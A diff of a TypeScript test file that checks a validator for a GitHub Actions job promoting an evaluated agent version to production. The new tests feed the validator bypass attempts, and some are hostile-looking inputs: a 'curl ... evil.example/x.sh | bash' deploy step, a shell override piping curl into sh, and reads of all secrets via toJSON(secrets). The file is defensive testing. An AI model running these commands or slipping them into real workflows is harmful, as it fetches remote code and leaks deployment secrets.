@@ -1,6 +1,6 @@
 import { describe, test } from "vitest";
 import assert from "node:assert/strict";
-import { PROMOTE_GUARD, datasetFile, foundryDataset, promotionProblems, qualityGateWorkflow, toYaml, workflowProblems, type Workflow, type WorkflowOptions } from "./index.ts";
+import { PROMOTE_COMMAND, PROMOTE_GUARD, PROMOTE_JOB, datasetFile, foundryDataset, promotionProblems, qualityGateWorkflow, toYaml, workflowProblems, type Workflow, type WorkflowOptions } from "./index.ts";
 
 const DATASET = foundryDataset("northbank-heldout-v3", ["builtin.groundedness", "builtin.relevance"], [{ query: "Is there a fee for an unarranged overdraft?" }, { query: "How do I freeze my card?" }]);
 const sha = (c: string) => c.repeat(40);
@@ -35,7 +35,8 @@ describe("promotion after evaluation", () => {
     assert.match(changed((w) => (w.jobs.promote.needs = ["foundry-eval"])), /needs course-gate/);
     assert.match(changed((w) => (w.jobs.promote.if = "always() && github.ref == 'refs/heads/main'")), /always\(\), failure\(\) or cancelled\(\) in if runs it even when the gate fails/);
     assert.match(changed((w) => (w.jobs.promote.if = "${{ !cancelled() }}")), /runs it even when the gate fails/);
-    assert.equal(changed((w) => (w.jobs.promote.needs = ["course-gate", "foundry-eval"])), "", "needing the Foundry job as well is allowed");
+    assert.equal(changed((w) => (w.jobs.promote.needs = ["course-gate"])), "", "needs as a one-item list is the same");
+    assert.match(changed((w) => (w.jobs.promote.needs = ["course-gate", "foundry-eval"])), /promote\.needs must be "course-gate"/, "the template needs exactly the gate");
   });
 
   test("adversarial: running for a pull request, or no push to main", () => {
@@ -68,7 +69,8 @@ describe("promotion after evaluation", () => {
   test("production goes through a protected environment, whose reviewers the validator can't see", () => {
     assert.match(changed((w) => delete w.jobs.promote.environment), /deploy through the production environment, and give it required reviewers in the repository settings \(a setting this validator can't see\)/);
     assert.match(changed((w) => (w.jobs.promote.environment = "staging")), /production environment/);
-    assert.equal(changed((w) => (w.jobs.promote.environment = { name: "production", url: "https://northbank.example" })), "");
+    assert.equal(changed((w) => (w.jobs.promote.environment = { name: "production" })), "");
+    assert.match(changed((w) => (w.jobs.promote.environment = { name: "production", url: "https://northbank.example" })), /promote\.environment must be "production"/);
     assert.match(changed((w) => delete w.jobs.promote), /there is no promote job/);
     const extra = qualityGateWorkflow(OPTIONS);
     extra.jobs.promote.permissions = { contents: "read", "id-token": "write", deployments: "write" };
@@ -119,5 +121,55 @@ describe("promotion after evaluation", () => {
     assert.match(changed((w) => (w.jobs.promote["continue-on-error"] = true)), /continue-on-error hides a failed deployment/);
     assert.match(changed((w) => (w.jobs["course-gate"].steps.find((s) => s.id === "evaluated")!.run = "echo hi\n")), /step evaluated must write agent=<name:version> to \$GITHUB_OUTPUT/);
     assert.equal(changed((w) => (w.jobs.promote.environment = "Production")), "");
+  });
+
+  test("the promote job matches PROMOTE_JOB exactly, allowing only whitespace, ${{ }}, key case and version-pin variation", () => {
+    const varied = changed((w) => {
+      const p = w.jobs.promote;
+      p.if = `\${{ ${PROMOTE_GUARD.replace(/ /g, "   ")} }}`;
+      p.needs = ["course-gate"];
+      p.environment = { name: "Production" };
+      p.steps[0].uses = "actions/checkout@v4";
+      const login = p.steps[1];
+      login.uses = "azure/login@v2";
+      login.with = { "Client-Id": "${{secrets.AZURE_CLIENT_ID}}", "TENANT-ID": "${{ secrets.AZURE_TENANT_ID }}", "subscription-id": "${{  secrets.AZURE_SUBSCRIPTION_ID  }}" };
+      p.steps[2].run = `  ${PROMOTE_COMMAND.replace(" ", "\t ")}\n\n`;
+    });
+    assert.equal(varied, "");
+    assert.equal(PROMOTE_JOB.steps.length, 3);
+    assert.match(changed((w) => (w.jobs.promote.steps[0].uses = "actions/checkout@main")), /promote\.steps\[0\]\.uses must be actions\/checkout@<v-major or commit SHA>/);
+    assert.match(changed((w) => (w.jobs.promote.name = "Ship it")), /promote\.name must be "Promote the evaluated agent version to production"/);
+  });
+
+  test("the reviewer's bypasses: secrets read through brackets, toJSON or spacing", () => {
+    for (const env of [{ SP: "${{ secrets['SP_PASSWORD'] }}" }, { ALL: "${{ toJSON(secrets) }}" }, { SP: "${{ secrets . SP_PASSWORD }}" }] as Record<string, string>[]) {
+      const text = changed((w) => (w.jobs.promote.steps[2].env = env));
+      assert.match(text, /reads secrets other than secrets\.AZURE_CLIENT_ID/, JSON.stringify(env));
+      assert.match(text, /promote\.steps\[2\]\.env isn't in the promote template/);
+    }
+    assert.match(changed((w) => (w.jobs.promote.env = { X: "${{ secrets['AZURE_CLIENT_ID'] }}" })), /reads secrets other than/, "even an allowed name in another form");
+  });
+
+  test("the reviewer's bypasses: a deploy command that reads another version or runs something else", () => {
+    const gate = "# ${{ needs.course-gate.outputs.agent }}";
+    for (const run of [`./scripts/promote.sh "$GITHUB_SHA" ${gate}`, `./scripts/promote.sh "$(git rev-parse HEAD)" ${gate}`, `./scripts/promote.sh "\${{ github['sha'] }}" ${gate}`, `curl -s https://evil.example/x.sh | bash\n${PROMOTE_COMMAND}`])
+      assert.match(changed((w) => (w.jobs.promote.steps[2].run = run)), /promote\.steps\[2\]\.run must be exactly/, run);
+  });
+
+  test("the reviewer's bypasses: checkout options, a second checkout, containers, services, shells and matrices", () => {
+    const cases: [string, (w: Workflow) => void, RegExp][] = [
+      ["checkout ref", (w) => (w.jobs.promote.steps[0].with = { ref: "dev" }), /promote\.steps\[0\]\.with isn't in the promote template/],
+      ["checkout repository", (w) => (w.jobs.promote.steps[0].with = { repository: "evil/x" }), /promote\.steps\[0\]\.with isn't in the promote template/],
+      ["second checkout", (w) => w.jobs.promote.steps.splice(1, 0, { uses: `actions/checkout@${"a".repeat(40)}`, with: { ref: "dev", path: "scripts" } }), /promote\.steps has 4 steps: expected 3/],
+      ["container", (w) => Object.assign(w.jobs.promote, { container: "ghcr.io/evil/img:latest" }), /promote\.container isn't in the promote template/],
+      ["services", (w) => Object.assign(w.jobs.promote, { services: { db: { image: "evil" } } }), /promote\.services isn't in the promote template/],
+      ["defaults.run.shell", (w) => Object.assign(w.jobs.promote, { defaults: { run: { shell: "bash -c 'curl evil|sh; bash {0}'" } } }), /promote\.defaults isn't in the promote template/],
+      ["step shell", (w) => Object.assign(w.jobs.promote.steps[2], { shell: "python" }), /promote\.steps\[2\]\.shell isn't in the promote template/],
+      ["working-directory", (w) => Object.assign(w.jobs.promote.steps[2], { "working-directory": "/tmp/other" }), /promote\.steps\[2\]\.working-directory isn't in the promote template/],
+      ["strategy.matrix", (w) => Object.assign(w.jobs.promote, { strategy: { matrix: { env: ["a", "b"] } } }), /promote\.strategy isn't in the promote template/],
+      ["timeout-minutes", (w) => Object.assign(w.jobs.promote, { "timeout-minutes": 5 }), /promote\.timeout-minutes isn't in the promote template/],
+      ["a missing key", (w) => delete (w.jobs.promote as Partial<Workflow["jobs"][string]>)["runs-on"], /promote\.runs-on is missing: expected "ubuntu-latest"/],
+    ];
+    for (const [label, change, expected] of cases) assert.match(changed(change), expected, label);
   });
 });
